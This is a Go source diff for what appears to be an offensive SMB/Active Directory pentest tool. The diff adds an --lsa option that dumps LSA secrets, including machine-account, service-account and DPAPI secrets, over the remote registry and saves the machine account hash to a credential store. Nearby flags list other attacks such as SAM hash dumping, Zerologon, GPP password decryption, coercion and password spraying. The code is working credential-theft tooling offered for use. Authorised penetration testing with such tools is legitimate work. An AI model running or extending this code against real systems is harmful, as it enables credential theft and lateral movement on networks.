@@ -29,6 +29,7 @@ var (
 	smbHash              string
 	smbLocalAuth         bool
 	smbSAM               bool
+	smbLSA               bool
 	smbKerberos          bool
 	smbAESKey            string
 	smbCCache            string
@@ -814,6 +815,21 @@ func runSMB(cmd *cobra.Command, args []string) {
 			}
 		}
 
+		if smbLSA {
+			secrets, err := smbsecrets.DumpLSA(session)
+			if err != nil {
+				out.Failure(fmt.Sprintf("[SMB] LSA: %s", err.Error()))
+			} else {
+				out.Section("LSA Secrets", len(secrets))
+				for i, s := range secrets {
+					out.TreeEntryColored(fmt.Sprintf("%s: %s", s.Name, s.Value), core.ColorReset, i == len(secrets)-1)
+					if strings.HasPrefix(s.Name, "$MACHINE.ACC") {
+						db.AddCred(db.Cred{Domain: job.Target, Username: s.Name, Secret: s.Value, IsHash: true})
+					}
+				}
+			}
+		}
+
 		if smbExec != "" {
 			var output string
 			var err error
@@ -919,6 +935,7 @@ func init() {
 
 	smbCmd.Flags().BoolVar(&smbCheckShares, "shares", false, "Enumerate all shares via NetrShareEnum with access check (falls back to probing common names if denied)")
 	smbCmd.Flags().BoolVar(&smbSAM, "sam", false, "Dump local SAM NT hashes via remote registry (requires local admin)")
+	smbCmd.Flags().BoolVar(&smbLSA, "lsa", false, "Dump LSA secrets ($MACHINE.ACC, service accounts, DPAPI) via remote registry (requires local admin)")
 	smbCmd.Flags().BoolVar(&smbNullSession, "null-session", false, "Check for null/anonymous session")
 	smbCmd.Flags().BoolVar(&smbGPPPasswords, "gpp-passwords", false, "Search SYSVOL for GPP cpasswords and decrypt them (MS14-025)")
 	smbCmd.Flags().BoolVar(&smbRIDBrute, "rid-brute", false, "Enumerate users/groups via SAMR (RID cycling fallback if enumeration denied)")
@@ -947,7 +964,7 @@ func init() {
 	smbCmd.Flags().BoolVar(&smbPasswordSpray, "password-spray", false, "Test credentials only (no enumeration) - use with -u file and -p password")
 	smbCmd.Flags().BoolVar(&smbContinueOnSuccess, "continue-on-success", false, "During --password-spray, keep testing a user's remaining passwords after a valid one is found (default: stop per user/host)")
 	smbCmd.Flags().IntVar(&smbLockoutThreshold, "lockout-threshold", 0, "Domain lockout threshold: during --password-spray, stop at threshold-1 attempts per user/host to avoid locking accounts (0 = disabled)")
-	for _, f := range []string{"shares", "sam", "null-session", "gpp-passwords", "rid-brute", "rid-start", "rid-end", "local-groups", "sessions", "loggedon-users", "who-has-priv", "server-info", "services", "enum-av", "services-filter", "check-autologon", "enum-rpc", "coerce-to", "coerce-method", "zerologon", "lsa-settings", "exec", "exec-method", "no-output", "spider", "spider-filter", "depth", "password-spray", "continue-on-success", "lockout-threshold"} {
+	for _, f := range []string{"shares", "sam", "lsa", "null-session", "gpp-passwords", "rid-brute", "rid-start", "rid-end", "local-groups", "sessions", "loggedon-users", "who-has-priv", "server-info", "services", "enum-av", "services-filter", "check-autologon", "enum-rpc", "coerce-to", "coerce-method", "zerologon", "lsa-settings", "exec", "exec-method", "no-output", "spider", "spider-filter", "depth", "password-spray", "continue-on-success", "lockout-threshold"} {
 		smbCmd.Flags().SetAnnotation(f, "group", []string{"Enumeration"})
 	}
 
